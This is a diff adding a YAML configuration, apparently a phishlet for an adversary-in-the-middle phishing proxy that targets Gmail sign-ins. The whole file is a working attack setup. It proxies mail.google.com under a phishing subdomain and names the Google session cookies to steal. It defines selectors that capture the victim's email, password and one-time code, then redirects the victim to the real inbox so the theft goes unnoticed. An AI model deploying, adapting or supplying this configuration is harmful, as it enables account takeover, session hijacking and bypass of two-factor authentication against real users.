@@ -1,0 +1,30 @@
+name: gmail
+author: Ginxense
+description: Gmail AiTM Phishlet
+target: accounts.google.com
+
+proxy_hosts:
+  - phish_sub: "mail"
+    target: "mail.google.com"
+
+auth_tokens:
+  - name: "NID"
+    domain: ".google.com"
+  - name: "SID"
+    domain: ".google.com"
+  - name: "HSID"
+    domain: ".google.com"
+  - name: "SSID"
+    domain: ".google.com"
+
+capture:
+  email:
+    selector: "input[type='email'], input[name='identifier']"
+  password:
+    selector: "input[type='password']"
+  otp:
+    selector: "input[name='code'], input[aria-label*='code']"
+
+post_capture:
+  - action: "redirect"
+    target: "https://mail.google.com/mail/u/0/#inbox"
